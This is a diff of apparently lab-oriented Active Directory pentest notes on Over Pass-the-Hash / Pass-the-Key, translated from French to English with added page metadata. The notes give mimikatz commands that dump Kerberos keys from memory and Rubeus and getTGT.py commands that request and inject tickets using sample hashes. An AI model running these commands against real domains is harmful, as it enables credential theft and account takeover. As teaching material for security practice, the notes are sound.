@@ -1,12 +1,32 @@
 ---
-icon: key
+description: >-
+  Active Directory security notes for Over Pass-the-Hash / Pass-the-Key, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
+icon: right-left
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
 # Over Pass-the-Hash / Pass-the-Key
 
-Kerberos supporte plusieurs types de clés, notamment `RC4`, `AES128` et `AES256`.
+Kerberos supports several key types, including `RC4`, `AES128`, and `AES256`.
 
-Avec `mimikatz`, la commande suivante ouvre une nouvelle session et modifie aussi le contexte Kerberos en mémoire.
+With `mimikatz`, the following command opens a new session and also modifies the Kerberos context in memory.
 
 ```bash
 .\mimikatz.exe
@@ -16,17 +36,17 @@ sekurlsa::pth /user:administrador /domain:whoami.local /ntlm:a87f3a337d73085c45f
 
 <figure><img src="../../.gitbook/assets/image (3312).png" alt=""><figcaption></figcaption></figure>
 
-Une fois ce contexte chargé, nous pouvons demander un TGT avec `Rubeus`.
+Once this context is loaded, we can request a TGT with `Rubeus`.
 
 ```bash
 .\Rubeus.exe asktgt /domain:whoami.local /user:administrador /rc4:a87f3a337d73085c45f9416be5787d86 /ptt
 ```
 
-Cette commande récupère le TGT du compte et l’injecte directement en mémoire.
+This command retrieves the TGT of the account and injects it directly into memory.
 
 <figure><img src="../../.gitbook/assets/{A29AAC3A-D054-4A2F-B395-DA99718358DD}.png" alt=""><figcaption></figcaption></figure>
 
-Pour voir les clés Kerberos présentes en mémoire pour un compte, nous pouvons utiliser `sekurlsa::ekeys`.
+To see the Kerberos keys present in memory for an account, we can use `sekurlsa::ekeys`.
 
 ```bash
 .\mimikatz.exe
@@ -34,17 +54,17 @@ Pour voir les clés Kerberos présentes en mémoire pour un compte, nous pouvons
 sekurlsa::ekeys
 ```
 
-Nous récupérons alors plusieurs représentations de la même clé, par exemple en `RC4` et en `AES256`.
+We then recover several representations of the same key, for example in `RC4` and in `AES256`.
 
 <figure><img src="../../.gitbook/assets/{2823A2EE-D1F2-42D4-A7E4-16FA91679A6C}.png" alt=""><figcaption></figcaption></figure>
 
-Nous pouvons ensuite demander un TGT avec la clé AES.
+We can then request a TGT with the AES key.
 
 ```bash
 .\Rubeus.exe asktgt /domain:whoami.local /user:administrador /aes256:ed4d2f076e72933e67f5da9e4f4e5f21da0ba8d491a20b40b4aaa377dc81d5b5 /ptt
 ```
 
-Sous Linux, la même opération peut se faire avec `getTGT.py`.
+Under Linux, the same operation can be done with `getTGT.py`.
 
 ```bash
 getTGT.py whoami.local/administrador -hashes :a87f3a337d73085c45f9416be5787d86 
